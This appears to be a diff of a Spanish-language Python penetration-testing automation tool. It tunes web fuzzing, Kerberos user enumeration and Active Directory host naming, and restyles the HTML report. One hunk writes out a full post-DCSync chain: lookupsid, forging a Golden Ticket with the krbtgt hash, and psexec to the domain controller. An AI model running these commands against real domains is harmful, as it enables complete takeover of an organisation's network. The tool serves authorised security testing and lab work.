@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.13.4"
+__version__ = "2.14.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -1916,6 +1916,40 @@ def run_ffuf(url, wordlist, outfile, scheme, extra, stealth=False, proxy=None, f
         return []
 
 
+def _collapse_catchall_hits(hits, min_count=40, frac=0.9, keep_sample=5):
+    """Un servidor mal configurado puede responder el MISMO código (500 el típico, a veces
+    200/403) a casi CUALQUIER ruta inexistente: ffuf lo marca como 'hit' porque ese código está
+    en su matcher por defecto (-mc 200,204,301,302,307,401,403,405,500), y con un wordlist grande
+    quedan decenas de miles de filas de puro ruido — caso real: una caja que devolvía 500 a todo
+    dejó 163 897 rutas idénticas → findings.json de 15 MB e informe ilegible (#23). Si un ÚNICO
+    status domina (≥frac del total Y ≥min_count en absoluto) es un catch-all del servidor: se
+    colapsa a una sola fila-resumen, conservando como muestra hasta `keep_sample` rutas de ese
+    status cuya longitud sea ATÍPICA (un 500 de tamaño distinto puede ser un error real / punto de
+    inyección, no el comodín). Puro y determinista (ordena la muestra) → testeable sin red. Por
+    debajo de los umbrales (cajas pequeñas, sin ruido) devuelve `hits` intacto. NO toca los hits
+    de otros status: los 200/301 reales (el índice, los directorios de verdad) se conservan todos."""
+    if len(hits) < min_count:
+        return hits
+    by_status = {}
+    for h in hits:
+        by_status[h.get("status")] = by_status.get(h.get("status"), 0) + 1
+    status, cnt = max(by_status.items(), key=lambda kv: kv[1])
+    if cnt < min_count or cnt < frac * len(hits):
+        return hits
+    others = [h for h in hits if h.get("status") != status]
+    mass = [h for h in hits if h.get("status") == status]
+    by_len = {}
+    for h in mass:
+        by_len[h.get("length")] = by_len.get(h.get("length"), 0) + 1
+    mode_len = max(by_len.items(), key=lambda kv: kv[1])[0]
+    atypical = sorted((h for h in mass if h.get("length") != mode_len),
+                      key=lambda h: (-(h.get("length") or 0), h.get("path") or ""))[:keep_sample]
+    collapsed_n = len(mass) - len(atypical)
+    summary = {"path": f"(+{collapsed_n} rutas más con {status} — catch-all del servidor, se omiten del informe)",
+               "status": status, "length": mode_len, "catchall": collapsed_n}
+    return others + atypical + [summary]
+
+
 def fuzz_dirs(ip, p, wordlists, ext, webdir, stealth=False, proxy=None, hostname=None, host_header=None):
     scheme = web_scheme(p)
     # host_header: fuzzear un vhost CONCRETO sin depender de DNS/hosts → conectamos a la IP
@@ -1982,7 +2016,10 @@ def fuzz_dirs(ip, p, wordlists, ext, webdir, stealth=False, proxy=None, hostname
             if redir:
                 hit["redir"] = redir
             hits[(path, r.get("status"))] = hit
-    return list(hits.values())
+    # #23: colapsa el catch-all (un status que el server devuelve a casi todo) antes de
+    # devolver — evita que web_hits/findings.json/informe se llenen de decenas de miles de
+    # filas de ruido idéntico. No afecta a cajas normales (umbrales dentro del helper).
+    return _collapse_catchall_hits(list(hits.values()))
 
 
 # Compartida con el bloque de katana (fp_web_slow): una ruta/URL con pinta de admin/backup/
@@ -2341,6 +2378,23 @@ def base_domain(d):
     if len(parts) >= 3 and ".".join(parts[-2:]) in _TWO_LEVEL_TLDS:
         return ".".join(parts[-3:])
     return ".".join(parts[-2:]) if len(parts) >= 2 else d
+
+
+# Zonas DNS / naming-contexts que Active Directory crea solo: DomainDnsZones y ForestDnsZones
+# (particiones de aplicación DNS), _msdcs (zona de localización de servicios) y los NC LDAP
+# Configuration/Schema. Al enumerar DNS/LDAP aparecen como FQDN (p. ej. 'DomainDnsZones.corp.local')
+# y es fácil confundirlos con el nombre de la máquina — NO lo son. Bug real (operador): Sauna salía
+# titulada 'domaindnszones.egotistical-bank.local' en lugar de 'sauna.egotistical-bank.local' solo
+# porque ordena antes alfabéticamente. Se excluyen como ETIQUETA de host del objetivo (el FQDN entero
+# sigue listado en la línea /etc/hosts, que es información válida).
+_AD_DNS_PARTITION_LABELS = frozenset(
+    {"domaindnszones", "forestdnszones", "_msdcs", "configuration", "schema"})
+
+
+def _is_ad_dns_artifact(host):
+    """True si la PRIMERA etiqueta de `host` es una zona/partición DNS autogenerada por AD
+    (_AD_DNS_PARTITION_LABELS) — no es el hostname de una máquina. Puro, sin red."""
+    return str(host).split(".", 1)[0].lower() in _AD_DNS_PARTITION_LABELS
 
 
 INTERESTING = [
@@ -2919,11 +2973,12 @@ def _awesome_mix_wordlist():
 # ya usa _SMALL_USERLISTS) — no hace falta instalar nada aparte, a diferencia de jsmith.txt/
 # awesome-mix-vol1.txt. Pese al nombre "10 million", el fichero real son ~624 000 líneas
 # (contadas contra el repo real de SecLists); el que de verdad tiene ~8.3 millones es
-# xato-net-10-million-usernames.txt SIN '-dup', deliberadamente NO usado aquí por su tamaño —
-# sigue reservado para --userenum-wordlist a mano. Nombres de pila reales (no patrones
-# first.last como jsmith/awesome-mix) — el ÚLTIMO escalón automático de kerbrute userenum
-# (operator-asked, tras un caso real donde ni jsmith.txt ni awesome-mix-vol1.txt pillaron
-# nombres de pila sueltos tipo 'charlie'/'admin' que SÍ encontró esta lista a mano).
+# xato-net-10-million-usernames.txt SIN '-dup'. Son nombres reales de brechas (no patrones
+# first.last como jsmith/awesome-mix). P6 (operator-asked, run real): esta lista YA NO es un
+# escalón automático de kerbrute userenum — ~624k entradas tardan 20-30 min, impracticable por
+# defecto, y un corpus de brechas es la lista equivocada para userenum (va bien para spraying/web).
+# Queda reservada al OPT-IN explícito con --userenum-wordlist; se referencia solo para la ruta y
+# el cap de tiempo.
 _XATO_DUP_USERLISTS = (
     "/usr/share/seclists/Usernames/xato-net-10-million-usernames-dup.txt",
     "/usr/share/wordlists/seclists/Usernames/xato-net-10-million-usernames-dup.txt",
@@ -2932,8 +2987,8 @@ _XATO_DUP_USERLISTS = (
 
 def _xato_dup_wordlist():
     """xato-net-10-million-usernames-dup.txt si está instalada (viene con el paquete apt
-    'seclists' — ver _XATO_DUP_USERLISTS), si no None. Último escalón de la cadena de
-    kerbrute userenum automática — ver _kerbrute_userenum."""
+    'seclists' — ver _XATO_DUP_USERLISTS), si no None. Ya NO se usa en el userenum automático
+    (P6): queda como referencia de ruta para el opt-in --userenum-wordlist — ver _kerbrute_userenum."""
     for c in _XATO_DUP_USERLISTS:
         if Path(c).is_file():
             return c
@@ -9061,28 +9116,25 @@ def _kerbrute_userenum(res, ip, domain, base):
     minutos) si está instalada, si no cae a una shortlist genérica (segundos) — ver
     _userenum_wordlist. Con --userenum-wordlist se le pasa una grande a conciencia.
 
-    Las TRES listas automáticas se corren SIEMPRE, incondicionalmente (operator-asked, tras
-    un caso real en vivo: jsmith.txt dio 0, awesome-mix-vol1.txt dio 1 ['administrator'] y
-    xato-net-10-million-usernames-dup.txt, lanzada A MANO después, dio ADEMÁS 'wreed11',
-    'printserver', 'kleo2' — usuarios REALES que ni jsmith ni awesome-mix iban a encontrar
-    NUNCA: jsmith/awesome-mix generan patrones first.last/flast de nombres comunes, mientras
-    que xato-dup es un corpus de nombres de usuario REALES vistos en brechas — formatos
-    distintos cazan gente distinta, no es que uno sea "mejor" que otro. Versión anterior:
-    "haz que palantir ejecute las 3 wordlists de usernames con kerbrute" tras ver ese hallazgo
-    en vivo). Antes la cadena paraba en el primer escalón con ≥1 usuario (pensado para ahorrar
-    tiempo con xato-dup, la más lenta) — eso es exactamente lo que se perdía 'wreed11' y
-    compañía: se queda SOLO con lo que encontró el primer acierto, sin seguir mirando. Ahora
-    se encadenan los 3 pases SIEMPRE que el automático sea el que arrancó con jsmith.txt
-    (--userenum-wordlist nunca escala: el operador ya decidió su lista) — un pase PARCIAL
-    (cortado por timeout) tampoco frena el siguiente escalón, porque el objetivo ya no es
-    "ahorrar tiempo parando pronto" sino cobertura máxima; cada escalón que no esté instalado
-    se deja como sugerencia MANUAL y la cadena sigue igual con el siguiente.
+    En automático se corren DOS listas CURADAS, siempre: jsmith.txt (nombres de empleado
+    realistas) y, como escalón, awesome-mix-vol1.txt (otros formatos first.last/flast). Se
+    encadenan incondicionalmente — un pase con ≥1 usuario NO frena el siguiente, porque cada
+    lista caza gente distinta (un caso real mostró awesome-mix sacando usuarios que jsmith no
+    encuentra: son patrones de formato distintos, no uno "mejor" que otro) y un pase PARCIAL
+    (cortado por timeout) tampoco corta la cadena; cada lista no instalada se deja como
+    sugerencia MANUAL y la cadena sigue.
 
-    Los usuarios hallados (en CUALQUIERA de los 3 pases) se vuelcan todos juntos, deduplicados,
-    a <base>/ad_users.txt (_merge_write_ad_users ya mezcla en vez de pisar — ver ahí) y los
-    '(sin pre-auth)' se marcan como AS-REP roastables. Devuelve True si algún pase de la cadena
-    encontró usuarios — el llamante (fp_kerberos) la usa para NO repetir su propia sugerencia
-    genérica de AS-REP roast."""
+    xato-net-10-million-usernames-dup.txt (corpus de nombres de usuario REALES de brechas,
+    ~624k entradas → 20-30 min) YA NO se lanza en automático (P6, operator-asked tras un run
+    real: por defecto era impracticable y es la lista equivocada para userenum — los corpus de
+    brechas sirven para spraying/web, NO para userenum rápido contra un DC). Queda como OPT-IN
+    explícito: se sugiere como next-step y el operador la activa con --userenum-wordlist <ruta>
+    si quiere exhaustividad. --userenum-wordlist nunca escala solo (el operador ya eligió lista).
+
+    Los usuarios hallados (en cualquiera de los pases) se vuelcan todos juntos, deduplicados, a
+    <base>/ad_users.txt (_merge_write_ad_users mezcla en vez de pisar — ver ahí) y los '(sin
+    pre-auth)' se marcan como AS-REP roastables. Devuelve True si algún pase encontró usuarios —
+    el llamante (fp_kerberos) la usa para NO repetir su sugerencia genérica de AS-REP roast."""
     kb = _kerbrute_bin()
     if not kb:
         res["missing"].append("kerbrute")
@@ -9105,11 +9157,14 @@ def _kerbrute_userenum(res, ip, domain, base):
             "mezcla de formatos, recomendada por su propio README — cubre patrones que jsmith.txt no prueba",
             manual_url="https://raw.githubusercontent.com/insidetrust/statistically-likely-usernames/master/awesome-mix-vol1.txt")
         found_any = found_any or users2
-        users3, _partial3 = _kerbrute_escalate(
-            res, kb, ip, domain, base, _xato_dup_wordlist(), "xato-net-10-million-usernames-dup.txt",
-            "nombres de pila REALES de una brecha, no patrones de formato — ya viene con el paquete apt 'seclists'",
-            manual_path="/usr/share/seclists/Usernames/xato-net-10-million-usernames-dup.txt")
-        found_any = found_any or users3
+        # P6 (operator-asked, run real): xato-net-10-million-usernames-dup.txt NO se lanza en
+        # automático — ~624k entradas (20-30 min), impracticable por defecto, y es la lista
+        # equivocada (corpus de brechas, no patrones de nombre). Queda como OPT-IN explícito.
+        res["next"].append(
+            f"kerbrute userenum -d {domain} --dc {ip} /usr/share/seclists/Usernames/xato-net-10-million-usernames-dup.txt"
+            "   # OPT-IN enum exhaustiva: nombres reales de brechas (~624k → 20-30 min, viene con el paquete 'seclists'). "
+            "NO se lanza solo; si lo quieres automático pásalo con --userenum-wordlist <ruta>. Regla: las listas "
+            "gigantes de brechas son para spraying/web, no para el userenum rápido por defecto.")
     return bool(found_any)
 
 
@@ -13845,16 +13900,27 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                            "derecho sin hacer el volcado masivo")
                 if krbtgt_hash:
                     res["findings"].append(("critica",
-                        f"LDAP (cred {u}): ¡DCSync permitido! hash de krbtgt recuperado ({krbtgt_hash}). "
-                        "Con él: Golden Ticket (ticketer.py) o volcado COMPLETO de NTDS (paso MANUAL)"))
+                        f"LDAP (cred {u}): ¡DCSync permitido! — se replicó la cuenta krbtgt con esta "
+                        f"credencial (-just-dc-user krbtgt, ejecutado arriba) y se recuperó su hash: "
+                        f"{krbtgt_hash}. Es la llave maestra del dominio → Golden Ticket (forja tickets "
+                        "para CUALQUIER usuario) o volcado COMPLETO de NTDS (paso MANUAL)"))
                     res["next"].append(
                         f"{secretsdump} {shown_hs}-just-dc {shown_target}   # DCSync confirmado arriba: "
                         "vuelca TODO NTDS (paso MANUAL de alto impacto, no se encadena solo)")
+                    # P7-A (operator-asked): el Golden Ticket es una cadena MANUAL completa — forjar →
+                    # usar — con el hash de krbtgt YA puesto. Antes solo se nombraba 'ticketer.py' sin el
+                    # comando entero; faltaban el SID del dominio (cómo sacarlo) y el paso de USAR el ticket.
                     res["next"].append(
-                        f"ticketer.py -nthash {krbtgt_hash} -domain-sid DOMAIN_SID -domain {domain} "
-                        "baduser   # Golden Ticket con el hash de krbtgt confirmado arriba (paso MANUAL) — "
-                        "sustituye DOMAIN_SID por el SID del dominio (p. ej. de 'lookupsid.py "
-                        f"{shown_target}' o de la salida de nxc --users, que lo trae por usuario)")
+                        f"impacket-lookupsid {shown_target}   # saca el SID del dominio (1ª línea: "
+                        "'[*] Domain SID is: S-1-5-21-…') — ticketer lo necesita para forjar el ticket")
+                    res["next"].append(
+                        f"impacket-ticketer -nthash {krbtgt_hash} -domain-sid DOMAIN_SID -domain {domain} "
+                        "Administrator   # forja el Golden Ticket para 'Administrator' (sustituye DOMAIN_SID por "
+                        "el de lookupsid) → crea Administrator.ccache en el directorio actual")
+                    res["next"].append(
+                        f"KRB5CCNAME=Administrator.ccache impacket-psexec -k -no-pass {domain}/Administrator@NETBIOS-DEL-DC.{domain}"
+                        f"   # usa el ticket forjado: shell en el DC por Kerberos (necesita el FQDN del DC en "
+                        f"/etc/hosts y el reloj sincronizado: sudo ntpdate -u {ip})")
             elif secretsdump and not domain:
                 res["next"].append(
                     f"{secretsdump} -just-dc-user krbtgt DOMINIO/{shlex.quote(u)}:*** @{ip}   # DCSync-rights "
@@ -15617,6 +15683,23 @@ _STRONG_KW_RE = re.compile(
     r"Domain Admins|Enterprise Admins|relay REFLEXIVO|open relay|FTP bounce", re.I)
 
 
+# P7-B (operator-asked): un paso PRE-FOOTHOLD / de sesión nula no tiene sentido como "siguiente
+# paso" de un hallazgo que YA tiene credenciales o admin. Marcadores inequívocos de sesión nula:
+# RID cycling anónimo ('queryuser <RID>' / 'brute de RIDs'), credenciales vacías ("-u '' -p ''") y
+# el flag -N (sin autenticación) de las herramientas SMB. No se intenta cubrir TODO enum anónimo
+# (eso sería la "gran revisión" por estado); solo los patrones claros que el operador señaló
+# saliendo en cards de "ya tienes Administrator (Pwn3d!)".
+_PRE_FOOTHOLD_STEP_RE = re.compile(
+    r"queryuser <RID>|brute de RIDs|-u '' -p ''|"
+    r"(?:smbclient|rpcclient|smbmap)\b[^\n]*\s-N\b", re.I)
+
+# Hallazgo POST-FOOTHOLD: ya hay una credencial válida / admin en mano para el objetivo
+# ('credencial aportada …', '(cred X): …', 'Pwn3d!', 'credencial … válida'). En estos, los pasos
+# pre-foothold de arriba se filtran del pool de comandos del quick win.
+_POST_FOOTHOLD_FINDING_RE = re.compile(
+    r"credencial aportada|\(cred [^)]|Pwn3d|credencial[^\n]*v[áa]lida", re.I)
+
+
 def _cmds_for(finding_text, next_steps, n=3):
     """Comandos de 'next' más RELEVANTES para ESTE hallazgo, no solo "los primeros N del
     footprint entero": un footprint (p. ej. fp_smb en un DC) acumula next-steps de VARIOS
@@ -15630,6 +15713,13 @@ def _cmds_for(finding_text, next_steps, n=3):
     orden original (compatibilidad con los hallazgos genéricos, que son la mayoría — no llevan
     un next-step dedicado y seguir sacando los primeros N sigue siendo lo correcto). Puro →
     testeable sin red."""
+    # P7-B: si el hallazgo es post-foothold (ya hay credencial/admin), descarta del pool los pasos
+    # pre-foothold de sesión nula — así el quick win cae en los pasos credenciales (shell/lateral/
+    # DCSync) y no en el RID-brute anónimo ni en las descargas -N que encabezan el footprint del
+    # protocolo. Si tras filtrar no queda nada, mejor sin comando que uno de otra fase (el hallazgo
+    # se sigue viendo en Quick Wins, solo sin un "$ ..." que no aplica a su estado).
+    if _POST_FOOTHOLD_FINDING_RE.search(finding_text):
+        next_steps = [c for c in next_steps if not _PRE_FOOTHOLD_STEP_RE.search(c)]
     kws = {m.group(0).lower() for m in _STRONG_KW_RE.finditer(finding_text)}
     if kws:
         matched = [c for c in next_steps if any(k in c.lower() for k in kws)]
@@ -15936,125 +16026,206 @@ def norm_ext(ext):
 
 # ───────────────────────── Informe HTML ─────────────────────────
 HTML_CSS = """
-:root{--bg:#0b0d0f;--panel:#12161a;--panel2:#161b21;--fg:#d9e0e6;--muted:#8b98a5;
---amber:#ffb000;--amber2:#ffd166;--green:#3fb950;--red:#f85149;--yel:#d29922;
---blue:#58a6ff;--border:#242c35}
+:root{
+--sans:-apple-system,BlinkMacSystemFont,"Segoe UI",system-ui,Roboto,"Helvetica Neue",Arial,"Noto Sans",sans-serif;
+--mono:ui-monospace,SFMono-Regular,"SF Mono",Menlo,Consolas,"Liberation Mono","Courier New",monospace;
+--bg:#0a0c10;--bg2:#070a0e;--panel:#12161d;--panel2:#171c25;--panel3:#1e242f;
+--border:#232a35;--border2:#313b49;
+--fg:#e7edf4;--muted:#9aa7b5;--faint:#6b7684;
+--amber:#f5b544;--amber2:#ffd27a;--amber-dim:#b4842e;--green:#49c96a;
+--crit:#ff5b6b;--crit-bg:#2a1016;--crit-bd:#5e1f27;
+--high:#ff9d48;--high-bg:#291a0c;--high-bd:#583717;
+--med:#ecc14a;--med-bg:#231d0a;--med-bd:#4c3f14;
+--info:#5aa9ff;--info-bg:#0f2133;--info-bd:#1d3e5e;
+--low:#8793a1;--low-bg:#181d24;--low-bd:#2b323d;
+--red:#ff5b6b;--yel:#ecc14a;--blue:#5aa9ff;
+--radius:12px;--shadow:0 1px 2px rgba(0,0,0,.4),0 6px 20px rgba(0,0,0,.22)}
 *{box-sizing:border-box}
 html{scroll-behavior:smooth}
 body{margin:0;background:var(--bg);color:var(--fg);
-font:14px/1.55 ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
-a{color:var(--blue);text-decoration:none}a:hover{text-decoration:underline}
-header{position:sticky;top:0;z-index:9;padding:14px 22px;
-background:linear-gradient(180deg,#0b0d0f 70%,#0b0d0fcc);
-border-bottom:1px solid var(--border);backdrop-filter:blur(6px)}
-header h1{margin:0;font-size:18px;color:var(--amber);letter-spacing:.5px}
-header h1 span{color:var(--muted);font-weight:400}
+font-family:var(--sans);font-size:14.5px;line-height:1.6;
+-webkit-font-smoothing:antialiased;text-rendering:optimizeLegibility}
+a{color:var(--amber);text-decoration:none}a:hover{text-decoration:underline}
+code,kbd{font-family:var(--mono)}
+::selection{background:rgba(245,181,68,.28)}
+/* ---------- header ---------- */
+header{position:sticky;top:0;z-index:30;padding:12px 24px;
+background:rgba(10,12,16,.84);border-bottom:1px solid var(--border);
+backdrop-filter:blur(12px);-webkit-backdrop-filter:blur(12px);
+display:flex;align-items:center;gap:16px;flex-wrap:wrap}
+.brand{font-family:var(--mono);font-size:17px;font-weight:700;color:var(--amber);
+letter-spacing:.5px;display:flex;align-items:center;gap:9px}
+.brand .dot{width:9px;height:9px;border-radius:50%;background:var(--amber);
+box-shadow:0 0 12px var(--amber);flex:none}
+.hmeta{color:var(--muted);font-size:12.5px;line-height:1.45}
+.hmeta b{color:var(--fg);font-weight:600}
+.hexpo{margin-left:auto}
+.expo-chip{display:inline-flex;align-items:center;gap:8px;font-size:12px;font-weight:700;
+padding:6px 13px;border-radius:999px;border:1px solid var(--border2);background:var(--panel)}
+.expo-chip .dotc{width:8px;height:8px;border-radius:50%;flex:none}
+h1{margin:0;font-size:18px}
 .sub{color:var(--muted);font-size:12px;margin-top:3px}
-.wrap{max-width:1100px;margin:0 auto;padding:22px}
-.cards{display:flex;flex-wrap:wrap;gap:12px;margin:0 0 20px}
-.card{flex:1 1 150px;background:var(--panel);border:1px solid var(--border);
-border-radius:10px;padding:14px 16px}
-.card .n{font-size:26px;font-weight:700;color:var(--amber)}
-.card .l{color:var(--muted);font-size:12px;text-transform:uppercase;letter-spacing:.5px}
-.toolbar{display:flex;gap:10px;align-items:center;margin:0 0 16px;flex-wrap:wrap}
-.toolbar input{flex:1;min-width:200px;background:var(--panel);border:1px solid var(--border);
-color:var(--fg);border-radius:8px;padding:8px 12px;font:inherit}
-.btn{background:var(--panel2);border:1px solid var(--border);color:var(--fg);
-border-radius:8px;padding:8px 12px;cursor:pointer;font:inherit}
-.btn:hover{border-color:var(--amber)}
-.sevbar{display:flex;gap:8px;flex-wrap:wrap;margin:2px 0 14px}
-.findings{background:var(--panel);border:1px solid var(--border);border-radius:10px;
-padding:6px 0;margin:0 0 20px}
-.f{display:flex;gap:10px;align-items:baseline;padding:7px 16px;border-top:1px solid var(--border)}
-.f>span:last-child,.f>div{min-width:0;overflow-wrap:anywhere}
-.f:first-child{border-top:none}
-.badge{font-size:11px;font-weight:700;padding:2px 8px;border-radius:999px;white-space:nowrap}
-.critica{background:#4a0f12;color:#ff6b6b;border:1px solid #7a1419;font-weight:800}
-.alta{background:#3d1416;color:var(--red);border:1px solid #5c1a1d}
-.media{background:#3a2d0a;color:var(--yel);border:1px solid #5c470f}
-.info{background:#0d2a44;color:var(--blue);border:1px solid #11395c}
-.baja{background:#20262d;color:var(--muted);border:1px solid var(--border)}
-.conf{font-size:9.5px;font-weight:700;text-transform:uppercase;letter-spacing:.4px;
-padding:1px 6px;border-radius:999px;white-space:nowrap;opacity:.92}
-.c-confirmado{background:#0e2e1a;color:#5fd08a;border:1px solid #15502d}
-.c-inferido{background:#12243a;color:#7aa7d8;border:1px solid #1d3a5c}
-.c-heuristico{background:#211c10;color:#b89440;border:1px dashed #4a3f14}
-details{background:var(--panel);border:1px solid var(--border);border-radius:10px;
+/* ---------- layout ---------- */
+.wrap{max-width:1180px;margin:0 auto;padding:26px 24px 10px}
+h2.sec{font-size:12px;font-weight:700;text-transform:uppercase;letter-spacing:1px;
+color:var(--muted);margin:32px 0 13px;display:flex;align-items:center;gap:9px}
+h2.sec .star{color:var(--amber);font-size:14px}
+h2.sec .ct{color:var(--faint);font-weight:600}
+h2.sec:first-of-type{margin-top:4px}
+/* ---------- stat cards ---------- */
+.cards{display:grid;grid-template-columns:repeat(auto-fit,minmax(148px,1fr));gap:12px;margin:0 0 22px}
+.card{background:var(--panel);border:1px solid var(--border);border-radius:var(--radius);
+padding:15px 17px;box-shadow:var(--shadow)}
+.card .n{font-family:var(--mono);font-size:27px;font-weight:700;color:var(--fg);line-height:1.05}
+.card .l{color:var(--muted);font-size:11px;text-transform:uppercase;letter-spacing:.6px;margin-top:6px}
+.card.sev-critica{background:linear-gradient(165deg,var(--crit-bg),var(--panel) 72%);border-color:var(--crit-bd)}
+.card.sev-critica .n{color:var(--crit)}
+.card.sev-alta{background:linear-gradient(165deg,var(--high-bg),var(--panel) 72%);border-color:var(--high-bd)}
+.card.sev-alta .n{color:var(--high)}
+.card.accent .n{color:var(--amber)}
+.card .meter{margin-top:11px;height:5px;border-radius:3px;background:var(--panel3);overflow:hidden}
+.card .meter i{display:block;height:100%;border-radius:3px}
+/* ---------- hostbar / legend ---------- */
+.hostbar{color:var(--muted);font-size:12.5px;margin:0 0 16px;display:flex;gap:9px;align-items:center;flex-wrap:wrap}
+.hostbar code{color:var(--amber2);background:var(--panel);border:1px solid var(--border);
+border-radius:7px;padding:4px 9px}
+.legend{display:flex;flex-wrap:wrap;gap:8px 18px;margin:0 0 20px;padding:11px 15px;
+background:var(--panel);border:1px solid var(--border);border-radius:10px;font-size:11.5px;color:var(--muted)}
+.legend .grp{display:inline-flex;align-items:center;gap:7px 9px;flex-wrap:wrap}
+.legend .glbl{color:var(--faint);font-weight:700;text-transform:uppercase;letter-spacing:.5px;font-size:10px}
+.legend .it{display:inline-flex;align-items:center;gap:5px}
+.legend .sw{width:10px;height:10px;border-radius:3px;flex:none}
+/* ---------- findings ---------- */
+.findings{display:flex;flex-direction:column;gap:8px;margin:0 0 18px}
+.f{display:grid;grid-template-columns:auto 1fr;gap:4px 12px;align-items:start;
+background:var(--panel);border:1px solid var(--border);border-left:3px solid var(--border2);
+border-radius:10px;padding:12px 15px;box-shadow:var(--shadow)}
+.f .tags{display:flex;gap:7px;align-items:center;flex-wrap:wrap}
+.f .ftext{min-width:0;overflow-wrap:anywhere}
+.f.sev-critica{border-left-color:var(--crit);background:linear-gradient(90deg,var(--crit-bg),var(--panel) 55%)}
+.f.sev-alta{border-left-color:var(--high)}
+.f.sev-media{border-left-color:var(--med)}
+.f.sev-info{border-left-color:var(--info)}
+.f.sev-baja{border-left-color:var(--low)}
+.badge{font-family:var(--mono);font-size:10px;font-weight:700;letter-spacing:.5px;
+padding:3px 8px;border-radius:6px;white-space:nowrap}
+.badge.critica{background:var(--crit-bg);color:var(--crit);border:1px solid var(--crit-bd)}
+.badge.alta{background:var(--high-bg);color:var(--high);border:1px solid var(--high-bd)}
+.badge.media{background:var(--med-bg);color:var(--med);border:1px solid var(--med-bd)}
+.badge.info{background:var(--info-bg);color:var(--info);border:1px solid var(--info-bd)}
+.badge.baja{background:var(--low-bg);color:var(--low);border:1px solid var(--low-bd)}
+.conf{font-family:var(--mono);font-size:9px;font-weight:700;text-transform:uppercase;letter-spacing:.4px;
+padding:2px 6px;border-radius:5px;white-space:nowrap}
+.c-confirmado{background:#0e2e1a;color:#5fd08a;border:1px solid #1b5234}
+.c-inferido{background:#12243a;color:#7fb0e8;border:1px solid #1d3f63}
+.c-heuristico{background:#241f10;color:#cfa94a;border:1px dashed #4e4218}
+.dirigido{color:var(--green);font-weight:700;font-size:11px;white-space:nowrap}
+.generico{color:var(--faint);font-weight:700;font-size:11px;white-space:nowrap}
+/* ---------- severity filter chips ---------- */
+.sevbar{display:flex;gap:8px;flex-wrap:wrap;margin:0 0 15px}
+.sevchip{font-family:var(--mono);font-size:11px;font-weight:700;padding:5px 12px;border-radius:999px;
+cursor:pointer;border:1px solid var(--border2);background:var(--panel);color:var(--muted);
+user-select:none;transition:opacity .12s,border-color .12s}
+.sevchip .d{width:8px;height:8px;border-radius:50%;display:inline-block;margin-right:7px;vertical-align:-1px}
+.sevchip.off{opacity:.4}
+/* ---------- collapsibles ---------- */
+details{background:var(--panel);border:1px solid var(--border);border-radius:var(--radius);
 margin:0 0 12px;overflow:hidden}
-details[open]{box-shadow:0 0 0 1px var(--border)}
-summary{cursor:pointer;padding:13px 18px;font-weight:600;list-style:none;
-display:flex;align-items:center;gap:10px;user-select:none}
+details[open]{box-shadow:var(--shadow)}
+summary{cursor:pointer;padding:14px 18px;font-weight:600;list-style:none;
+display:flex;align-items:center;gap:10px;user-select:none;flex-wrap:wrap}
+summary:hover{background:var(--panel2)}
 summary::-webkit-details-marker{display:none}
-summary::before{content:"\\25B8";color:var(--amber);transition:transform .15s}
-details[open] summary::before{transform:rotate(90deg)}
-summary .tag{color:var(--muted);font-weight:400;font-size:12px}
+summary::before{content:"\\25B8";color:var(--amber);transition:transform .15s;flex:none}
+details[open]>summary::before{transform:rotate(90deg)}
+summary .tag{font-family:var(--mono);color:var(--faint);font-weight:400;font-size:12px;
+overflow-wrap:anywhere;min-width:0}
 summary .pill{margin-left:auto;font-size:11px;color:var(--muted);
-border:1px solid var(--border);border-radius:999px;padding:1px 9px}
-.body{padding:4px 18px 16px}
-h3{color:var(--amber2);font-size:13px;margin:16px 0 6px;letter-spacing:.3px}
-.subhead{color:var(--muted);font-size:11px;text-transform:uppercase;letter-spacing:.6px;
-margin:18px 0 8px;padding-top:14px;border-top:1px dashed var(--border)}
+border:1px solid var(--border2);border-radius:999px;padding:2px 10px}
+.body{padding:6px 18px 18px}
+h3{color:var(--amber2);font-size:13.5px;font-weight:700;margin:18px 0 8px;letter-spacing:.2px}
+.subhead{color:var(--muted);font-size:11px;text-transform:uppercase;letter-spacing:.7px;
+margin:20px 0 10px;padding-top:15px;border-top:1px dashed var(--border2)}
 .subhead:first-child{margin-top:4px;padding-top:0;border-top:none}
-details.attempts{background:var(--panel2);margin:10px 0;border-radius:8px;box-shadow:none}
-details.attempts summary{padding:9px 14px;font-weight:400;font-size:12.5px;color:var(--muted)}
+details.attempts{background:var(--panel2);margin:10px 0;border-radius:9px;box-shadow:none}
+details.attempts summary{padding:9px 14px;font-weight:500;font-size:12.5px;color:var(--muted)}
 details.attempts summary::before{color:var(--muted)}
 details.attempts .body{padding:2px 14px 10px}
-.cmd{color:var(--muted);font-size:12px;margin:12px 0 4px;word-break:break-all}
-.cmd .ok{color:var(--green)}.cmd .no{color:var(--muted)}
-.tip{color:var(--muted);font-size:12.5px;font-style:italic;margin:6px 0 2px;line-height:1.5}
-pre{background:#0a0c0e;border:1px solid var(--border);border-radius:8px;
-padding:12px 14px;overflow-x:auto;font-size:12.5px;line-height:1.5;margin:0;
-white-space:pre-wrap;overflow-wrap:anywhere;word-break:normal}
-.next{color:var(--amber2)}
-.next li{margin:3px 0}
-.why{color:var(--muted);font-size:12px;margin:0 0 8px;padding-left:16px;border-left:2px solid var(--border)}
+/* ---------- commands / tips / raw ---------- */
+.cmd{font-family:var(--mono);color:var(--fg);font-size:12.5px;line-height:1.55;margin:9px 0 0;
+background:var(--bg2);border:1px solid var(--border);border-radius:8px;
+padding:9px 12px;overflow-wrap:anywhere}
+.cmd .ok{color:var(--green)}.cmd .no{color:var(--faint)}
+.tip{font-size:13px;color:var(--muted);line-height:1.6;margin:9px 0 0;max-width:76ch;
+padding:9px 14px;background:var(--panel2);border-left:2px solid var(--amber-dim);border-radius:0 8px 8px 0}
+pre{background:var(--bg2);border:1px solid var(--border);border-radius:8px;
+padding:12px 14px;overflow-x:auto;font-family:var(--mono);font-size:12px;line-height:1.5;margin:8px 0 0;
+white-space:pre-wrap;overflow-wrap:anywhere;word-break:normal;max-height:460px;overflow-y:auto}
+.next{color:var(--amber2);margin:6px 0 0;padding-left:20px}
+.next li{margin:4px 0;line-height:1.5}
